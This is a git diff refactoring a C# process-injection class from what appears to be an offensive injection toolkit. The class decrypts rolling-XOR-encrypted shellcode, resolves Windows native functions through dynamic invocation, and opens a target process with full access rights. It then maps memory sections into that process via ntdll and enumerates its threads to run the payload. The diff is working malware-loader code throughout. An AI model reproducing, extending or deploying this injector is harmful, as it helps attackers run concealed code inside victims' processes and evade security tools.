@@ -6,7 +6,7 @@ using System.ComponentModel;
 
 namespace Injection
 {
-    class ProgramNtdll : IInjectionStrategy
+    class ProgramNtdll : InjectionStrategyAbstract
     {
 
         private static readonly uint SECTION_MAP_READ = 0x0004;
@@ -47,34 +47,11 @@ namespace Injection
         public delegate IntPtr OpenProcessDelegate(uint processAccess, bool bInheritHandle, int processId);
         
         private byte[] payload;
-        public void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
+        public override void Inject<T, U>(EncryptedPayload<T,U> encryptedPayload)
         {
             this.payload = CustomDecoder.DecryptRollingXORMultiSeed(encryptedPayload.shellcode, encryptedPayload.ivSeed);
         }
-        private string processName = "explorer";
-
-        public void SetProcessName(string processName)
-        {
-            this.processName = processName;
-        }
-        public void SetDownloadUrl(string downloadUrl)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-        public void SetPayloadName(string payloadName)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-        public void SetPayloadType(string payloadType)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-
-        public void SetPayloadReflectionString(string payloadReflectionString)
-        {
-            // This method is required by the IInjectionStrategy interface but is not used in this class.
-        }
-        public void run()
+        public override void run()
         {
             if (this.payload == null || this.payload.Length == 0)
             {
@@ -98,13 +75,12 @@ namespace Injection
             IntPtr hIsWow64Process = CoreDInvoke.GetNativeFunctionPointer("kernel32.dll", "IsWow64Process");
             IsWow64ProcessDelegate IsWow64Process = (IsWow64ProcessDelegate)Marshal.GetDelegateForFunctionPointer(hIsWow64Process, typeof(IsWow64ProcessDelegate));
 
-            Process[] targetProcess = Process.GetProcessesByName(this.processName);
-            if (targetProcess.Length == 0)
+            int pid = GetProcessId();
+            if (pid == -1)
             {
-                Console.WriteLine($"{this.processName} process not found.");
                 return;
             }
-            IntPtr hremoteProcess = OpenProcess(0x001F0FFF, false, targetProcess[0].Id);
+            IntPtr hremoteProcess = OpenProcess(0x001F0FFF, false, pid);
             IntPtr hlocalProcess = Process.GetCurrentProcess().Handle;
 
             int len = this.payload.Length;
@@ -133,7 +109,7 @@ namespace Injection
 
             Marshal.Copy(this.payload, 0, localBaseAddress, this.payload.Length);
             List<int> threadList = new List<int>();
-            ProcessThreadCollection threadsBefore = Process.GetProcessById(targetProcess[0].Id).Threads;
+            ProcessThreadCollection threadsBefore = Process.GetProcessById(pid).Threads;
             foreach (ProcessThread thread in threadsBefore)
             {
                 threadList.Add(thread.Id);
